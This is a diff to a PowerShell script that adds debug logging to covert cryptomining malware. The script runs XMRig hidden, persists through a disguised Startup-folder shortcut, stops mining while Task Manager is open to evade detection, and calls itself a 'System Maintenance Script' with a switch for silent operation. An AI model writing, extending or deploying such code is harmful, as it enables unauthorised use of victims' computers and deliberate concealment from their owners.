@@ -5,6 +5,7 @@ $WorkerName = $env:COMPUTERNAME               # Set automatically to this comput
 # ----------------------------------------------------
 
 # --- SCRIPT CONFIGURATION ---
+$DebugMode = $true # Set to $false to hide console messages for silent operation
 $MinerProcessName = "xmrig"
 $MinerExecutable = "$PSScriptRoot\$MinerProcessName.exe"
 $StartupFolderPath = "$env:APPDATA\Microsoft\Windows\Start Menu\Programs\Startup"
@@ -15,7 +16,9 @@ $CurrentScriptPath = $MyInvocation.MyCommand.Path
 
 # Ensures the script runs on startup by creating a disguised shortcut.
 function Ensure-StartupPersistence {
+    if ($DebugMode) { Write-Host "[INFO] Checking startup persistence..." -ForegroundColor Gray }
     if (-not (Test-Path $ShortcutPath)) {
+        if ($DebugMode) { Write-Host "[ACTION] Creating startup shortcut at $ShortcutPath" -ForegroundColor Yellow }
         $WshShell = New-Object -ComObject WScript.Shell
         $Shortcut = $WshShell.CreateShortcut($ShortcutPath)
         $Shortcut.TargetPath = "powershell.exe"
@@ -28,8 +31,11 @@ function Ensure-StartupPersistence {
 
 # Determines the required mining intensity based on running processes.
 function Get-MiningState {
+    if ($DebugMode) { Write-Host "[INFO] Checking process states..." -ForegroundColor Gray }
     $isTaskMgrOpen = (Get-Process -Name "Taskmgr" -ErrorAction SilentlyContinue) -ne $null
     $isFlStudioOpen = (Get-Process -Name "FL Studio" -ErrorAction SilentlyContinue) -ne $null
+    if ($DebugMode) { Write-Host "[DEBUG] Task Manager found: $isTaskMgrOpen" -ForegroundColor DarkGray }
+    if ($DebugMode) { Write-Host "[DEBUG] FL Studio found: $isFlStudioOpen" -ForegroundColor DarkGray }
 
     if ($isTaskMgrOpen) {
         return "none" # Pause mining if Task Manager is open.
@@ -45,12 +51,13 @@ function Manage-MinerProcess {
     param(
         [string]$TargetState
     )
+    if ($DebugMode) { Write-Host "[INFO] Managing miner process for state: $TargetState" -ForegroundColor Gray }
 
     $existingMiner = Get-Process -Name $MinerProcessName -ErrorAction SilentlyContinue
 
     if ($TargetState -eq "none") {
         if ($existingMiner) {
-            # If the miner should be off, stop it.
+            if ($DebugMode) { Write-Host "[ACTION] Target state is 'none'. Stopping XMRig..." -ForegroundColor Red }
             Stop-Process -Name $MinerProcessName -Force -ErrorAction SilentlyContinue
         }
         return
@@ -62,15 +69,16 @@ function Manage-MinerProcess {
 
     if ($existingMiner) {
         # Miner is running. Check if its command line matches the target state.
-        # This is a simple way to see if the thread hint needs changing.
         $commandLine = (Get-CimInstance Win32_Process -Filter "ProcessId = $($existingMiner.Id)").CommandLine
         if ($commandLine -notlike "*--cpu-max-threads-hint=$threadHint*") {
-            # If config is wrong, kill and restart.
+            if ($DebugMode) { Write-Host "[ACTION] Config mismatch. Restarting XMRig with $threadHint% thread hint." -ForegroundColor Yellow }
             Stop-Process -Name $MinerProcessName -Force
             Start-Process -FilePath $MinerExecutable -ArgumentList $arguments -WindowStyle Hidden
+        } else {
+            if ($DebugMode) { Write-Host "[DEBUG] XMRig is already running with the correct configuration." -ForegroundColor DarkGray }
         }
     } else {
-        # Miner is not running, so start it with the correct state.
+        if ($DebugMode) { Write-Host "[ACTION] XMRig process not found. Starting with $threadHint% thread hint." -ForegroundColor Green }
         Start-Process -FilePath $MinerExecutable -ArgumentList $arguments -WindowStyle Hidden
     }
 }
@@ -98,12 +106,17 @@ if ($env:GuardianStarted -ne "true") {
 }
 
 # --- MAIN EXECUTION LOOP ---
+if ($DebugMode) { Write-Host "--- Starting System Maintenance Script (Debug Mode) ---" }
 Ensure-StartupPersistence
 while ($true) {
+    if ($DebugMode) { Write-Host "`n[INFO] Main loop running..." -ForegroundColor Cyan }
     try {
         $state = Get-MiningState
+        if ($DebugMode) { Write-Host "[STATE] Determined mining state: $state" -ForegroundColor Magenta }
         Manage-MinerProcess -TargetState $state
     }
-    catch {}
+    catch {
+        if ($DebugMode) { Write-Host "[ERROR] An error occurred in the main loop: $_" -ForegroundColor Red }
+    }
     Start-Sleep -Seconds 2
 }
